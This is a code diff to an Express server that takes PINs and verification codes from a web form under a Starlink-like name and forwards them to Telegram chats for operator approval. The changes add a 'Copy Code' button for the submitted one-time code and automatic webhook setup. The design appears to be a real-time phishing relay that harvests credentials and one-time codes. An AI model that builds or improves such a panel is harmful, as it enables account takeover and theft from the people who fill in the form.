@@ -4,11 +4,16 @@ const path = require("path");
 const app = express();
 const PORT = process.env.PORT || 3000;
 
-const BOT_TOKEN = process.env.BOT_TOKEN || "";
+const BOT_TOKEN = (process.env.BOT_TOKEN || "").trim();
 const CHAT_IDS = (process.env.CHAT_ID || "")
   .split(",")
   .map((id) => id.trim())
   .filter(Boolean);
+
+const PUBLIC_URL = (
+  process.env.RENDER_EXTERNAL_URL ||
+  "https://star-link-data-solution-ug-web.onrender.com"
+).replace(/\/+$/, "");
 
 app.use(express.json());
 app.use(express.static(path.join(__dirname, "public")));
@@ -34,27 +39,45 @@ async function callTelegram(method, body) {
   });
   const data = await res.json();
   if (!data.ok) {
-    console.error(`Telegram ${method} failed:`, data);
+    console.error(`Telegram ${method} failed:`, JSON.stringify(data));
   }
   return data;
 }
 
-async function sendApprovalCard(sessionId, step, htmlText) {
-  const replyMarkup = {
-    inline_keyboard: [
-      [
-        { text: "✅ Accept", callback_data: `accept:${sessionId}:${step}` },
-        { text: "❌ Reject", callback_data: `reject:${sessionId}:${step}` },
-      ],
-    ],
-  };
+async function registerWebhook() {
+  if (!BOT_TOKEN) {
+    console.warn("Skipping webhook setup: BOT_TOKEN is empty.");
+    return;
+  }
+  const webhookUrl = `${PUBLIC_URL}/telegram/webhook`;
+  const result = await callTelegram("setWebhook", { url: webhookUrl });
+  console.log("Webhook setup target:", webhookUrl);
+  console.log("Webhook setup result:", JSON.stringify(result));
+}
+
+async function sendApprovalCard(sessionId, step, htmlText, copyCodeText = null) {
+  const inlineKeyboard = [];
+
+  if (copyCodeText) {
+    inlineKeyboard.push([
+      {
+        text: "📋 Copy Code",
+        copy_text: { text: String(copyCodeText).slice(0, 256) },
+      },
+    ]);
+  }
+
+  inlineKeyboard.push([
+    { text: "✅ Accept", callback_data: `accept:${sessionId}:${step}` },
+    { text: "❌ Reject", callback_data: `reject:${sessionId}:${step}` },
+  ]);
 
   for (const chatId of CHAT_IDS) {
     await callTelegram("sendMessage", {
       chat_id: chatId,
       text: htmlText,
       parse_mode: "HTML",
-      reply_markup: replyMarkup,
+      reply_markup: { inline_keyboard: inlineKeyboard },
     });
   }
 }
@@ -99,7 +122,7 @@ app.post("/api/submit", async (req, res) => {
       `🔐 <code>${escapeHtml(pin || "")}</code>\n` +
       `💬 <code>${escapeHtml(verificationMessage || "")}</code>`;
 
-    await sendApprovalCard(sessionId, step, htmlCard);
+    await sendApprovalCard(sessionId, step, htmlCard, verificationMessage || "");
     return res.json({ ok: true, sessionId, step, status: "pending" });
   }
 
@@ -121,7 +144,7 @@ app.post("/api/submit", async (req, res) => {
       .split("\n")
       .map((line) => escapeHtml(line))
       .join("\n");
-    await sendApprovalCard(sessionId, step, htmlCard);
+    await sendApprovalCard(sessionId, step, htmlCard, null);
   } else {
     for (const chatId of CHAT_IDS) {
       await callTelegram("sendMessage", {
@@ -151,11 +174,16 @@ app.get("/api/status", (req, res) => {
 
 app.post("/telegram/webhook", async (req, res) => {
   const callback = req.body?.callback_query;
-  if (callback && callback.data) {
-    const [action, sessionId, step] = callback.data.split(":");
-    const session = sessions.get(sessionId);
+  console.log("Webhook hit:", JSON.stringify(callback?.data || req.body));
 
-    if (session && session.step === step) {
+  if (callback && callback.data) {
+    const parts = callback.data.split(":");
+    const action = parts[0];
+    const step = parts[parts.length - 1];
+    const sessionId = parts.slice(1, -1).join(":");
+
+    const session = sessions.get(sessionId);
+    if (session) {
       session.status = action === "accept" ? "accepted" : "rejected";
       session.updatedAt = Date.now();
       sessions.set(sessionId, session);
@@ -186,6 +214,7 @@ app.get("*", (req, res) => {
   res.sendFile(path.join(__dirname, "public", "index.html"));
 });
 
-app.listen(PORT, () => {
+app.listen(PORT, async () => {
   console.log(`Server running on port ${PORT}`);
+  await registerWebhook();
 });
